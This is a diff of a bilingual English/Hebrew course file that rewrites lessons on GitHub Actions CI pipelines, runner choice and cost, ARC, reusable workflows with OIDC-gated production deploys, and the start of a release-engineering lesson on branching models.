+<p><strong>Path filters.</strong> In a monorepo, <code>on: pull_request: paths: ['services/api/**']</code> stops every PR from running every pipeline. Add one required "summary" job, so that branch protection still works when a workflow is skipped.</p>
+<p>All of this assumes a machine that runs the job. Whose machine is it, and what does it cost?</p>`,
+        he: `<p>רוב הזמן ב-pipeline איטי הולך על עבודה שחוזרת על עצמה, או על עבודה שמחכה בתור בלי סיבה. ה-workflow הזה מטפל בשתיהן. חפש ארבעה דברים: <code>concurrency</code>, <code>timeout-minutes</code>, <code>matrix</code> ו-<code>cache</code>:</p>
+<pre>name: ci
 on: [pull_request]
 concurrency:
   group: ci-\${{ github.workflow }}-\${{ github.event.pull_request.number }}
@@ -196,7 +219,7 @@ jobs:
     strategy:
       fail-fast: false
       matrix:
-        node: [20, 22]
+        node: [22, 24]
         shard: [1, 2, 3, 4]
     steps:
       - uses: actions/checkout@&lt;sha&gt;
@@ -204,25 +227,25 @@ jobs:
         with: { node-version: "\${{ matrix.node }}", cache: npm }
       - run: npm ci
       - run: npx jest --shard=\${{ matrix.shard }}/4</pre>
-<ul>
-<li><strong>Cache</strong>: מפתח לפי hash של ה-lockfile (<code>hashFiles('**/package-lock.json')</code>). כל repo מקבל 10 GB של cache כברירת מחדל; רשומות שלא נגעו בהן 7 ימים נמחקות. ריצות של PR יכולות לקרוא caches מה-branch של ה-base אבל לכתוב רק ל-scope של ה-ref שלהן — זה מה שמונע מ-PR זדוני להרעיל את ה-cache של main.</li>
-<li><strong>Matrix</strong>: עד 256 jobs ל-matrix. מפצלים test suites איטיים (8 shards של suite של 24 דקות ≈ 4 דקות בזמן אמיתי, אותן דקות בחשבון ועוד overhead של setup).</li>
-<li><strong>Concurrency</strong>: ל-PR-ים, <code>cancel-in-progress: true</code>. ל-deploys, group כמו <code>deploy-production</code> עם <code>cancel-in-progress: false</code> — הריצות עומדות בתור אחת-אחת, וריצה ממתינה חדשה מחליפה ריצה ממתינה ישנה, כך שאף פעם אין שני deploys שמתחרים על אותה סביבה.</li>
-<li><strong>Path filters</strong>: <code>on: pull_request: paths: ['services/api/**']</code> ב-monorepo מונע מכל PR להריץ כל pipeline. תצמיד לזה job "summary" שהוא required, כדי שה-branch protection ימשיך לעבוד גם כש-workflow מדולג.</li>
-</ul>`
+<p><strong>Cache.</strong> השורה <code>cache: npm</code> שומרת את החבילות שהורדו, עם מפתח שנוצר מה-hash של ה-lockfile. כשכותבים את המפתח לבד, זה <code>hashFiles('**/package-lock.json')</code>. כל repo מקבל 10 GB של cache כברירת מחדל, ורשומות שאף אחד לא השתמש בהן 7 ימים נמחקות. PR יכול לקרוא את ה-cache של branch היעד (ה-base), אבל כותב רק ל-scope שלו, ולכן PR זדוני לא יכול להרעיל את ה-cache של main.</p>
+<p><strong>Matrix.</strong> אותו job רץ פעם אחת לכל צירוף, כאן 2 גרסאות × 4 shards = 8 jobs, והמגבלה היא 256. חלוקה של suite שלוקח 24 דקות ל-8 shards נותנת בערך 4 דקות בשעון. משלמים על אותן דקות, ועוד על ה-setup של כל shard.</p>
+<p><strong>Concurrency.</strong> ב-PR, כל push חדש הופך את הריצה הקודמת למיותרת, ולכן <code>cancel-in-progress: true</code> עוצר אותה. deploy הוא המקרה ההפוך, כי לא רוצים לחתוך אותו באמצע. השתמש ב-group כמו <code>deploy-production</code> עם <code>cancel-in-progress: false</code>: אחד רץ, אחד מחכה, וחדש מחליף את זה שמחכה. כך שני deploys אף פעם לא מתחרים על אותה סביבה. אם כל אחד מהם חייב לרוץ, <code>queue: max</code> שומר עד 100 בתור.</p>
+<p><strong>Path filters.</strong> ב-monorepo, <code>on: pull_request: paths: ['services/api/**']</code> מונע מכל PR להריץ כל pipeline. הוסף job אחד של "summary" שהוא required, כדי שה-branch protection ימשיך לעבוד גם כש-workflow מדולג.</p>
+<p>כל זה מניח שיש מכונה שמריצה את ה-job. של מי המכונה, וכמה היא עולה?</p>`
       }
     },
     {
-      h: { en: "Runners: hosted, self-hosted, ephemeral, ARC — and cost", he: "Runners: hosted, self-hosted, ephemeral, ARC — ועלות" },
+      h: { en: "Runners: whose machine, and what it costs", he: "Runners: של מי המכונה, וכמה היא עולה" },
       body: {
-        en: `<p><strong>GitHub-hosted</strong> runners are a fresh VM per job, destroyed afterwards — the safest default. Billing is per minute on private repos (standard runners are free on public repos); plans include 2,000 (Free), 3,000 (Team) or 50,000 (Enterprise) Linux minutes a month. Windows minutes cost about 2× Linux and macOS about 10×, so a macOS-heavy iOS pipeline is often the biggest line on the bill. Larger runners (4-64 vCPU, GPU, ARM) cost proportionally more per minute but often finish faster.</p>
-<p><strong>Self-hosted</strong> runners make sense for private-network access (deploy into a VPC with no public endpoint), special hardware, or very high volume. Rules:</p>
+        en: `<p>By default it's GitHub's. A <strong>GitHub-hosted</strong> runner is a fresh VM for each job, destroyed afterwards, and that makes it the safest choice. It's free on public repos (standard runners) and billed per minute on private ones.</p>
+<p>Each plan includes a monthly amount in dollars: $12 (Free), $18 (Team) or $300 (Enterprise Cloud). On a standard Linux runner that is 2,000, 3,000 or 50,000 minutes. A Windows minute costs about 1.7× a Linux one, and a macOS minute about 10×, so an iOS pipeline is often the biggest line on the bill. Larger runners (4-64 vCPU, GPU, ARM) cost more per minute, but often finish sooner.</p>
+<p><strong>Self-hosted</strong> runners make sense when you need a private network (deploying into a VPC with no public endpoint), special hardware, or very high volume. Now the machine is your responsibility, and there are three rules:</p>
 <ul>
-<li><strong>Ephemeral only</strong> (<code>./config.sh --ephemeral</code>): one job, then the runner deregisters and the machine is destroyed. A persistent runner lets job N plant a backdoor that steals job N+1's secrets.</li>
-<li><strong>Never</strong> attach self-hosted runners to public repos — any fork PR can run code on them.</li>
-<li>Separate runner groups per trust level (PR builds vs prod deploys), restricted to specific repos.</li>
+<li><strong>Ephemeral only</strong> (<code>./config.sh --ephemeral</code>): one job, then the runner deregisters and the machine is destroyed. On a permanent runner, job N can plant a backdoor that steals the secrets of job N+1.</li>
+<li><strong>Never</strong> attach them to public repos, because any PR from a fork can run code on them.</li>
+<li>Separate runner groups by trust level (PR builds and prod deploys), each limited to specific repos.</li>
 </ul>
-<p><strong>Actions Runner Controller (ARC)</strong> runs ephemeral runners as Pods on Kubernetes, autoscaled from the job queue:</p>
+<p>If you already run Kubernetes, <strong>Actions Runner Controller (ARC)</strong> does this for you. It creates ephemeral runners as Pods, according to the job queue. In the second command, look at the minimum and the maximum:</p>
 <pre>helm install arc --namespace arc-systems --create-namespace \\
   oci://ghcr.io/actions/actions-runner-controller-charts/gha-runner-scale-set-controller
 
@@ -233,15 +256,18 @@ helm install arc-linux --namespace arc-runners --create-namespace \\
   oci://ghcr.io/actions/actions-runner-controller-charts/gha-runner-scale-set
 
 # workflow:  runs-on: arc-linux</pre>
-<blockquote>💡 Real world: authenticate ARC with a GitHub App (not a PAT), put runner Pods on a dedicated node pool with no IAM role beyond what builds need, and block the cloud metadata endpoint (169.254.169.254) from runner Pods — otherwise every build inherits the node's cloud identity. Docker-in-Docker requires privileged Pods; prefer rootless BuildKit or Kaniko-style builders.</blockquote>`,
-        he: `<p>Runners מסוג <strong>GitHub-hosted</strong> הם VM טרי לכל job שנמחק בסוף — ברירת המחדל הכי בטוחה. החיוב הוא לפי דקה ב-repos פרטיים (runners סטנדרטיים חינם ב-repos ציבוריים); התוכניות כוללות 2,000 (Free), 3,000 (Team) או 50,000 (Enterprise) דקות Linux בחודש. דקת Windows עולה בערך פי 2 מ-Linux ודקת macOS בערך פי 10, אז pipeline של iOS שנשען על macOS הוא לרוב השורה הכי גדולה בחשבון. Larger runners (4-64 vCPU, GPU, ARM) עולים יותר לדקה באופן יחסי אבל לרוב מסיימים מהר יותר.</p>
-<p>Runners מסוג <strong>self-hosted</strong> הגיוניים כשצריך גישה לרשת פרטית (deploy לתוך VPC בלי endpoint ציבורי), חומרה מיוחדת, או נפח מאוד גבוה. הכללים:</p>
+<p>With <code>minRunners=0</code> you pay nothing while no job is waiting, and <code>maxRunners=50</code> is the ceiling. A workflow picks this group with <code>runs-on: arc-linux</code>.</p>
+<blockquote>💡 Real world: authenticate ARC with a GitHub App, not a PAT. Put the runner Pods on their own node pool, with no IAM role beyond what builds need, and block their access to the cloud metadata endpoint (169.254.169.254). Otherwise every build inherits the node's cloud identity. Docker-in-Docker needs privileged Pods, so prefer rootless BuildKit. Kaniko, once a common alternative, was archived in 2025.</blockquote>
+<p>One repo is now in good shape. What about the other 199?</p>`,
+        he: `<p>כברירת מחדל, של GitHub. runner מסוג <strong>GitHub-hosted</strong> הוא VM טרי לכל job, שנמחק בסוף, ולכן זו הבחירה הכי בטוחה. הוא חינם ב-repos ציבוריים (runners סטנדרטיים), ומחויב לפי דקה ב-repos פרטיים.</p>
+<p>כל תוכנית כוללת סכום חודשי בדולרים: $12 ב-Free, $18 ב-Team ו-$300 ב-Enterprise Cloud. ב-runner סטנדרטי של Linux אלה 2,000 דקות, 3,000 דקות או 50,000 דקות. דקת Windows עולה בערך פי 1.7 מדקת Linux, ודקת macOS בערך פי 10, ולכן pipeline של iOS הוא לא פעם השורה הכי גדולה בחשבון. Larger runners (בין 4 ל-64 vCPU, או GPU, או ARM) עולים יותר לדקה, אבל לרוב מסיימים מוקדם יותר.</p>
+<p>runners מסוג <strong>self-hosted</strong> הגיוניים כשצריך רשת פרטית (deploy לתוך VPC בלי endpoint ציבורי), חומרה מיוחדת או נפח גבוה מאוד. עכשיו המכונה באחריותך, ויש שלושה כללים:</p>
 <ul>
-<li><strong>רק ephemeral</strong> (<code>./config.sh --ephemeral</code>): job אחד, ואז ה-runner מוריד את הרישום שלו והמכונה נהרסת. Runner קבוע מאפשר ל-job מספר N לשתול backdoor שגונב את ה-secrets של job מספר N+1.</li>
-<li><strong>אף פעם</strong> לא לחבר runners מסוג self-hosted ל-repos ציבוריים — כל PR מ-fork יכול להריץ עליהם קוד.</li>
-<li>Runner groups נפרדים לכל רמת אמון (builds של PR מול deploys לפרוד), מוגבלים ל-repos ספציפיים.</li>
+<li><strong>רק ephemeral</strong> (<code>./config.sh --ephemeral</code>): job אחד, ואז ה-runner מבטל את הרישום שלו והמכונה נהרסת. ב-runner קבוע, job מספר N יכול לשתול backdoor שגונב את ה-secrets של job מספר N+1.</li>
+<li><strong>אף פעם</strong> לא מחברים אותם ל-repos ציבוריים, כי כל PR מ-fork יכול להריץ עליהם קוד.</li>
+<li>מפרידים runner groups לפי רמת אמון (builds של PR לחוד, deploys לפרוד לחוד), וכל אחת מוגבלת ל-repos מסוימים.</li>
 </ul>
-<p><strong>Actions Runner Controller (ARC)</strong> מריץ runners ephemeral כ-Pods על Kubernetes, עם autoscaling לפי תור ה-jobs:</p>
+<p>אם כבר יש לך Kubernetes, <strong>Actions Runner Controller (ARC)</strong> עושה את זה בשבילך. הוא יוצר runners ephemeral בתור Pods, לפי תור ה-jobs. בפקודה השנייה, הסתכל על המינימום ועל המקסימום:</p>
 <pre>helm install arc --namespace arc-systems --create-namespace \\
   oci://ghcr.io/actions/actions-runner-controller-charts/gha-runner-scale-set-controller
 
@@ -252,13 +278,15 @@ helm install arc-linux --namespace arc-runners --create-namespace \\
   oci://ghcr.io/actions/actions-runner-controller-charts/gha-runner-scale-set
 
 # workflow:  runs-on: arc-linux</pre>
-<blockquote>💡 Real world: תאמת את ARC עם GitHub App (לא PAT), תשים את ה-Pods של ה-runners על node pool ייעודי בלי IAM role מעבר למה שה-builds צריכים, ותחסום מה-Pods של ה-runners את ה-metadata endpoint של הענן (169.254.169.254) — אחרת כל build יורש את ה-identity של ה-node. Docker-in-Docker דורש Pods מסוג privileged; עדיף BuildKit במצב rootless או builders בסגנון Kaniko.</blockquote>`
+<p>עם <code>minRunners=0</code> לא משלמים כלום כשאף job לא מחכה, ו-<code>maxRunners=50</code> הוא התקרה. workflow בוחר בקבוצה הזאת עם <code>runs-on: arc-linux</code>.</p>
+<blockquote>💡 מהשטח: אמת את ARC עם GitHub App, לא עם PAT. שים את ה-Pods של ה-runners על node pool משלהם, בלי IAM role מעבר למה שה-builds צריכים, וחסום להם את ה-metadata endpoint של הענן (169.254.169.254). אחרת כל build יורש את הזהות של ה-node בענן. Docker-in-Docker דורש Pods מסוג privileged, ולכן עדיף BuildKit במצב rootless. Kaniko, שהיה פעם חלופה נפוצה, עבר ל-archive ב-2025.</blockquote>
+<p>repo אחד נמצא עכשיו במצב טוב. ומה עם 199 האחרים?</p>`
       }
     },
     {
-      h: { en: "Reusable workflows, environments and required reviewers", he: "Reusable workflows, environments ו-required reviewers" },
+      h: { en: "One pipeline for 200 repos", he: "pipeline אחד ל-200 repos" },
       body: {
-        en: `<p>With 200 repos, copy-pasted deploy YAML drifts within months. A <strong>reusable workflow</strong> is a central, versioned pipeline that repos call like a function:</p>
+        en: `<p>If each of the 200 repos has its own copy of the deploy YAML, the copies drift apart within months. A <strong>reusable workflow</strong> is one central, versioned pipeline that repos call like a function. Here is the function, with two inputs:</p>
 <pre># acme/platform-workflows/.github/workflows/deploy.yml
 on:
   workflow_call:
@@ -272,16 +300,18 @@ jobs:
     permissions: { contents: read, id-token: write }
     steps:
       - run: echo "deploying \${{ inputs.service }}"</pre>
+<p>And here is the call from a product repo. It's pinned by SHA, like any other action:</p>
 <pre># caller in acme/api
 jobs:
   prod:
     uses: acme/platform-workflows/.github/workflows/deploy.yml@&lt;sha&gt;
     with: { service: api, environment: production }
     secrets: inherit</pre>
-<p>The OIDC token of a job inside a reusable workflow carries a <code>job_workflow_ref</code> claim. Customize the <code>sub</code> claim to include it and your cloud role can say: "only the platform team's deploy workflow may deploy to prod" — app teams cannot write their own deploy steps around the guardrails.</p>
-<p><strong>Environments</strong> (<code>environment: production</code>) are where governance lives: required reviewers (up to 6 people/teams, with "prevent self-review"), a wait timer, allowed deployment branches/tags (only <code>main</code> or <code>v*</code> tags), and environment-scoped secrets that a job only receives after the gates pass. Combined with an OIDC trust policy on <code>environment:production</code>, a workflow on a random branch cannot even obtain prod credentials.</p>
-<blockquote>⚠️ Production tip: human approval on every prod deploy feels safe but turns into rubber-stamping at 20 deploys/day. Prefer automated gates (tests, canary analysis, SLO burn) and keep human approval for infra changes, first deploys of a service, or freeze periods.</blockquote>`,
-        he: `<p>עם 200 repos, YAML של deploy שהועתק מ-repo ל-repo מתפזר לכל הכיוונים תוך כמה חודשים. <strong>Reusable workflow</strong> הוא pipeline מרכזי עם גרסאות, ש-repos קוראים לו כמו לפונקציה:</p>
+<p>This also gives you control. The OIDC token of a job inside a reusable workflow carries a <code>job_workflow_ref</code> claim, which names the workflow file. Add it to the <code>sub</code> claim, and the cloud role can say: "only the platform team's deploy workflow may deploy to prod". An app team can't write its own deploy steps around the guardrails.</p>
+<p>The human rules live in <strong>environments</strong> (<code>environment: production</code>): up to 6 required reviewers, people or teams, with "prevent self-review"; a wait timer; the branches and tags that may deploy (only <code>main</code>, or <code>v*</code> tags); and secrets that a job receives only after the gates pass. On private repos, required reviewers need GitHub Enterprise. Together with a trust policy on <code>environment:production</code>, a workflow on a random branch can't even get prod credentials.</p>
+<blockquote>⚠️ Production tip: a human approval on every prod deploy feels safe, but at 20 deploys/day it becomes a rubber stamp. Prefer automatic gates (tests, canary analysis, SLO burn), and keep people for infra changes, the first deploy of a service, or freeze periods.</blockquote>
+<p>Compare this with the ten-minute version from the opening. There is no stored key, the actions are pinned, each job gets only its own permissions, and the environment decides who can reach prod. Remember one thing: a workflow is code that holds your cloud. To continue, read <a href="#/lesson/release-engineering">Release Engineering</a>, about what the pipeline should ship, and <a href="#/lesson/staff-supply-chain">Software Supply Chain</a>.</p>`,
+        he: `<p>אם לכל אחד מ-200 ה-repos יש עותק משלו של ה-YAML, העותקים מתרחקים זה מזה תוך חודשים. <strong>Reusable workflow</strong> הוא pipeline מרכזי אחד עם גרסאות, ש-repos קוראים לו כמו לפונקציה. הנה הפונקציה, עם שני inputs:</p>
 <pre># acme/platform-workflows/.github/workflows/deploy.yml
 on:
   workflow_call:
@@ -295,15 +325,17 @@ jobs:
     permissions: { contents: read, id-token: write }
     steps:
       - run: echo "deploying \${{ inputs.service }}"</pre>
+<p>והנה הקריאה מה-repo של מוצר. היא נעולה לפי SHA, כמו כל action אחר:</p>
 <pre># caller in acme/api
 jobs:
   prod:
     uses: acme/platform-workflows/.github/workflows/deploy.yml@&lt;sha&gt;
     with: { service: api, environment: production }
     secrets: inherit</pre>
-<p>ל-OIDC token של job שרץ בתוך reusable workflow יש claim בשם <code>job_workflow_ref</code>. אם תתאים את ה-claim שנקרא <code>sub</code> כך שיכלול אותו, ה-role בענן יכול להגיד: "רק ה-workflow של צוות ה-platform רשאי לעשות deploy לפרוד" — צוותי האפליקציה לא יכולים לכתוב steps משלהם שעוקפים את ה-guardrails.</p>
-<p><strong>Environments</strong> (<code>environment: production</code>) הם המקום של ה-governance: required reviewers (עד 6 אנשים או צוותים, עם "prevent self-review"), wait timer, branches ו-tags מורשים ל-deploy (רק <code>main</code> או tags של <code>v*</code>), ו-secrets ברמת הסביבה ש-job מקבל רק אחרי שכל ה-gates עברו. יחד עם trust policy של OIDC על <code>environment:production</code>, workflow מ-branch אקראי לא יכול אפילו להשיג credentials לפרוד.</p>
-<blockquote>⚠️ Production tip: אישור אנושי על כל deploy לפרוד מרגיש בטוח, אבל ב-20 deploys ביום זה הופך לחותמת גומי. עדיף gates אוטומטיים (טסטים, canary analysis, SLO burn) ולהשאיר אישור אנושי לשינויי תשתית, ל-deploy ראשון של שירות או לתקופות freeze.</blockquote>`
+<p>זה נותן גם שליטה. ב-OIDC token של job בתוך reusable workflow יש claim בשם <code>job_workflow_ref</code>, שאומר מהו קובץ ה-workflow. הוסף אותו ל-claim שנקרא <code>sub</code>, וה-role בענן יכול להגיד: "רק ה-workflow של צוות ה-platform רשאי לעשות deploy לפרוד". צוות אפליקציה לא יכול לכתוב steps משלו שעוקפים את ה-guardrails.</p>
+<p>הכללים האנושיים נמצאים ב-<strong>environments</strong> (השורה <code>environment: production</code>): עד 6 required reviewers, אנשים או צוותים, עם "prevent self-review"; טיימר המתנה; ה-branches וה-tags שמותר להם לעשות deploy (רק <code>main</code>, או tags של <code>v*</code>); ו-secrets ש-job מקבל רק אחרי שכל ה-gates עברו. ב-repos פרטיים, required reviewers דורשים GitHub Enterprise. יחד עם trust policy על <code>environment:production</code>, workflow מ-branch אקראי לא יכול אפילו להשיג credentials לפרוד.</p>
+<blockquote>⚠️ טיפ לפרודקשן: אישור אנושי על כל deploy לפרוד מרגיש בטוח, אבל ב-20 deploys ביום הוא הופך לחותמת גומי. עדיף gates אוטומטיים (טסטים, canary analysis, SLO burn), ולהשאיר אנשים לשינויי תשתית, ל-deploy ראשון של שירות או לתקופות freeze.</blockquote>
+<p>השווה את זה לגרסה של עשר הדקות מהפתיחה. אין מפתח שמור, ה-actions נעולים, כל job מקבל רק את ההרשאות שלו, וה-environment קובע מי מגיע לפרוד. זכור דבר אחד: workflow הוא קוד שמחזיק את הענן שלך. להמשך, קרא על <a href="#/lesson/release-engineering">Release Engineering</a>, על מה שה-pipeline אמור לשחרר, ועל <a href="#/lesson/staff-supply-chain">Software Supply Chain</a>.</p>`
       }
     }
   ],
@@ -328,7 +360,7 @@ jobs:
   interview: [
     {
       q: { en: "How do you let GitHub Actions deploy to AWS without storing any AWS keys?", he: "איך נותנים ל-GitHub Actions לעשות deploy ל-AWS בלי לשמור שום מפתח של AWS?" },
-      a: { en: "Register token.actions.githubusercontent.com as an IAM OIDC provider, create a role whose trust policy allows sts:AssumeRoleWithWebIdentity only when aud is sts.amazonaws.com and sub equals repo:org/repo:environment:production. The job requests id-token: write, gets a signed JWT, exchanges it for 15-60 minute credentials. Nothing static exists to leak; scope the role's permissions to the deploy and use a separate read-only role for PRs.", he: "רושמים את token.actions.githubusercontent.com כ-OIDC provider ב-IAM, יוצרים role שה-trust policy שלו מתיר sts:AssumeRoleWithWebIdentity רק כש-aud הוא sts.amazonaws.com ו-sub שווה ל-repo:org/repo:environment:production. ה-job מבקש id-token: write, מקבל JWT חתום ומחליף אותו ב-credentials ל-15-60 דקות. אין שום דבר סטטי שיכול לדלוף; מגבילים את ההרשאות של ה-role ל-deploy בלבד ונותנים role נפרד ו-read-only ל-PR-ים." }
+      a: { en: "Register token.actions.githubusercontent.com as an IAM OIDC provider, create a role whose trust policy allows sts:AssumeRoleWithWebIdentity only when aud is sts.amazonaws.com and sub equals repo:org/repo:environment:production (in repos created after July 15, 2026, sub also carries the numeric owner and repo IDs). The job requests id-token: write, gets a signed JWT, exchanges it for 15-60 minute credentials. Nothing static exists to leak; scope the role's permissions to the deploy and use a separate read-only role for PRs.", he: "רושמים את token.actions.githubusercontent.com כ-OIDC provider ב-IAM, יוצרים role שה-trust policy שלו מתיר sts:AssumeRoleWithWebIdentity רק כש-aud הוא sts.amazonaws.com ו-sub שווה ל-repo:org/repo:environment:production (ב-repos שנוצרו אחרי 15 ביולי 2026, sub כולל גם את המזהים המספריים של הבעלים ושל ה-repo). ה-job מבקש id-token: write, מקבל JWT חתום ומחליף אותו ב-credentials ל-15-60 דקות. אין שום דבר סטטי שיכול לדלוף; מגבילים את ההרשאות של ה-role ל-deploy בלבד ונותנים role נפרד ו-read-only ל-PR-ים." }
     },
     {
       q: { en: "Why pin actions by SHA if you trust the vendor?", he: "למה לנעול actions לפי SHA אם אתה סומך על הספק?" },
@@ -345,7 +377,7 @@ jobs:
         { en: "Nothing — fork PRs never run workflows", he: "כלום — PR-ים מ-fork אף פעם לא מריצים workflows" }
       ],
       answer: 1,
-      explain: { en: "Fork PRs run the untrusted PR code, so GitHub withholds secrets and downgrades the token to read-only. pull_request_target is the variant that runs the base workflow with secrets.", he: "PR-ים מ-fork מריצים קוד לא אמין, אז GitHub לא מעביר secrets ומוריד את ה-token ל-read-only. pull_request_target הוא הווריאנט שמריץ את ה-workflow של ה-base עם secrets." }
+      explain: { en: "Fork PRs run the untrusted PR code, so GitHub withholds secrets and downgrades the token to read-only. pull_request_target is the variant that runs the default branch's workflow with secrets.", he: "PR-ים מ-fork מריצים קוד לא אמין, אז GitHub לא מעביר secrets ומוריד את ה-token ל-read-only. pull_request_target הוא הווריאנט שמריץ את ה-workflow מ-branch ברירת המחדל עם secrets." }
     },
     {
       q: { en: "Which OIDC trust condition is safest for a prod deploy role?", he: "איזה condition ב-trust של OIDC הכי בטוח ל-role של deploy לפרוד?" },
@@ -367,7 +399,7 @@ jobs:
         { en: "Fails the second and third runs", he: "מכשיל את הריצה השנייה והשלישית" }
       ],
       answer: 2,
-      explain: { en: "A concurrency group allows one running and one pending run. A newer pending run replaces the older pending one; with cancel-in-progress false the running deploy is never interrupted.", he: "Concurrency group מאפשר ריצה אחת שרצה ואחת שממתינה. ריצה ממתינה חדשה מחליפה את הממתינה הישנה; עם cancel-in-progress false ה-deploy שרץ אף פעם לא נקטע." }
+      explain: { en: "By default a concurrency group allows one running and one pending run (queue: max lets more of them wait). A newer pending run replaces the older pending one; with cancel-in-progress false the running deploy is never interrupted.", he: "כברירת מחדל, concurrency group מאפשר ריצה אחת שרצה ואחת שממתינה (עם queue: max יותר ריצות יכולות לחכות). ריצה ממתינה חדשה מחליפה את הממתינה הישנה; עם cancel-in-progress false ה-deploy שרץ אף פעם לא נקטע." }
     },
     {
       q: { en: "Why are persistent self-hosted runners dangerous even on a private repo?", he: "למה self-hosted runners קבועים מסוכנים גם ב-repo פרטי?" },
@@ -397,16 +429,23 @@ window.INFRA.lessons.push({
     en: "Integrate on trunk, version with semver derived from conventional commits, build one immutable artifact and promote it by digest through environments, and decide per change whether to roll back or roll forward — the release process should be boring and reversible.",
     he: "עושים integration על trunk, נותנים גרסאות לפי semver שנגזרות מ-conventional commits, בונים artifact אחד immutable ומקדמים אותו לפי digest בין הסביבות, ומחליטים לכל שינוי אם עושים rollback או roll-forward — תהליך השחרור צריך להיות משעמם והפיך."
   },
+  intro: {
+    en: `<p>It's release day. Forty changes have been waiting for a month, two of them conflict, and nobody is sure whether the image that passed staging is the one going to production. If something breaks, "roll back" is a word in the document, and not something anyone has tried.</p>
+<p>Teams that release many times a day aren't braver. They made each release small, boring and reversible. By the end of this lesson you'll be able to do the same: choose a branching model, number versions automatically, ship the exact bytes that were tested, and know in advance how to go back.</p>`,
+    he: `<p>יום release. ארבעים שינויים מחכים כבר חודש, שניים מהם מתנגשים, ואף אחד לא בטוח שה-image שעבר את staging הוא זה שעולה לפרוד. אם משהו יישבר, "rollback" הוא מילה במסמך, ולא משהו שמישהו ניסה.</p>
+<p>צוותים שמשחררים הרבה פעמים ביום לא אמיצים יותר. הם הפכו כל שחרור לקטן, משעמם והפיך. בסוף השיעור תדע לעשות את זה גם אתה: לבחור מודל branches, למספר גרסאות אוטומטית, לשחרר בדיוק את הבייטים שנבדקו, ולדעת מראש איך חוזרים אחורה.</p>`
+  },
   analogy: {
     en: "Think of a train station. Continuous deployment is a tram that leaves whenever a passenger boards; a release train leaves every two weeks at 09:00 sharp — if your change misses it, it takes the next one, the train never waits. Build once, promote many is putting the passenger in one sealed carriage: the same carriage rolls through every station, you only change the destination sign.",
     he: "תחשוב על תחנת רכבת. Continuous deployment זה רכבת קלה שיוצאת בכל פעם שעולה נוסע; release train יוצאת כל שבועיים ב-09:00 בדיוק — אם השינוי שלך פספס אותה, הוא עולה על הבאה, הרכבת לא מחכה. Build once, promote many זה לשים את הנוסע בקרון אחד אטום: אותו קרון עובר בכל התחנות, ומחליפים רק את שלט היעד."
   },
   sections: [
     {
-      h: { en: "Branching: trunk-based vs GitFlow", he: "Branching: trunk-based מול GitFlow" },
+      h: { en: "Branching: where the forty changes wait", he: "Branching: איפה מחכים ארבעים השינויים" },
       body: {
-        en: `<p><strong>GitFlow</strong> (2010) uses long-lived <code>develop</code> and <code>main</code>, plus <code>feature/*</code>, <code>release/*</code> and <code>hotfix/*</code> branches. It fits software shipped as discrete versions that you support in parallel (an on-prem product with v3 and v4 in the field). For a SaaS deploying daily it is pure overhead: features sit for weeks on branches, merges are big and painful, and "what is in prod" requires archaeology. Its own author added a note in 2020 recommending simpler flows for continuously delivered software.</p>
-<p><strong>Trunk-based development</strong>: everyone merges small changes into <code>main</code> at least daily; branches live hours, not weeks. Unfinished work hides behind <strong>feature flags</strong>, not branches. DORA research consistently links trunk-based development (≤3 active branches, merging at least daily, no code freezes) with higher delivery performance.</p>
+        en: `<p>Changes pile up on branches, so we start there. <strong>GitFlow</strong> (2010) keeps two permanent branches, <code>develop</code> and <code>main</code>, and adds <code>feature/*</code>, <code>release/*</code> and <code>hotfix/*</code>. It suits software that ships as separate versions you support in parallel, like an on-prem product with v3 and v4 at customers.</p>
+<p>For a SaaS that deploys daily it's only overhead. Features sit on branches for weeks, merges are big and painful, and finding out what runs in prod takes detective work. In 2020 its own author added a note that recommends simpler flows for software that is delivered continuously.</p>
+<p>In <strong>trunk-based development</strong> everyone merges small changes into <code>main</code> at least daily, and a branch lives for hours. Unfinished work is merged too, but hidden behind a <strong>feature flag</strong>, a switch in the code. DORA's research consistently links this way of working (≤3 active branches, merging at least daily, no code freezes) with better delivery performance. Compare the two by how long a change waits:</p>
 <table>
 <tr><th></th><th>Trunk-based</th><th>GitFlow</th></tr>
 <tr><td>Branch lifetime</td><td>hours to 1-2 days</td><td>days to weeks</td></tr>
@@ -414,10 +453,12 @@ window.INFRA.lessons.push({
 <tr><td>Incomplete features</td><td>feature flags</td><td>long feature branches</td></tr>
 <tr><td>Fits</td><td>SaaS, services, continuous delivery</td><td>versioned products with parallel support</td></tr>
 </table>
-<p>A useful middle ground for products: trunk-based development <em>plus</em> short-lived release branches cut from main (<code>release/2.3</code>) that only receive cherry-picked fixes.</p>
-<blockquote>💡 Real world: at scale, trunk-based needs a <strong>merge queue</strong> (GitHub merge queue, Bors, Mergify): PRs are tested against the latest main plus the PRs ahead of them, so two green PRs can't combine into a red main.</blockquote>`,
-        he: `<p><strong>GitFlow</strong> (2010) משתמש ב-<code>develop</code> ו-<code>main</code> שחיים לאורך זמן, ועוד branches של <code>feature/*</code>, <code>release/*</code> ו-<code>hotfix/*</code>. הוא מתאים לתוכנה שמשוחררת בגרסאות נפרדות שתומכים בהן במקביל (מוצר on-prem עם v3 ו-v4 אצל לקוחות). ל-SaaS שעושה deploy כל יום זה overhead נטו: features יושבים שבועות על branches, ה-merges גדולים וכואבים, ולהבין "מה רץ בפרוד" דורש ארכיאולוגיה. הכותב המקורי בעצמו הוסיף ב-2020 הערה שממליצה על flows פשוטים יותר לתוכנה שמשוחררת ברציפות.</p>
-<p><strong>Trunk-based development</strong>: כולם עושים merge לשינויים קטנים ל-<code>main</code> לפחות פעם ביום; branches חיים שעות, לא שבועות. עבודה לא גמורה מוסתרת מאחורי <strong>feature flags</strong>, לא מאחורי branches. מחקרי DORA מקשרים שוב ושוב trunk-based development (עד 3 branches פעילים, merge לפחות פעם ביום, בלי code freezes) עם ביצועי delivery גבוהים יותר.</p>
+<p>There is a useful middle ground for products: trunk-based development <em>plus</em> short release branches cut from main (<code>release/2.3</code>), which receive only cherry-picked fixes.</p>
+<blockquote>💡 Real world: with many developers, trunk-based needs a <strong>merge queue</strong> (GitHub merge queue, Mergify). It tests each PR against the latest main plus the PRs ahead of it, so two green PRs can't combine into a red main.</blockquote>
+<p>When main moves all day, which commit is "version 2.4"?</p>`,
+        he: `<p>שינויים נערמים על branches, אז נתחיל שם. <strong>GitFlow</strong> (2010) מחזיק שני branches קבועים, <code>develop</code> ו-<code>main</code>, ומוסיף <code>feature/*</code>, <code>release/*</code> ו-<code>hotfix/*</code>. הוא מתאים לתוכנה שמשוחררת בגרסאות נפרדות שתומכים בהן במקביל, כמו מוצר on-prem עם v3 ו-v4 אצל לקוחות.</p>
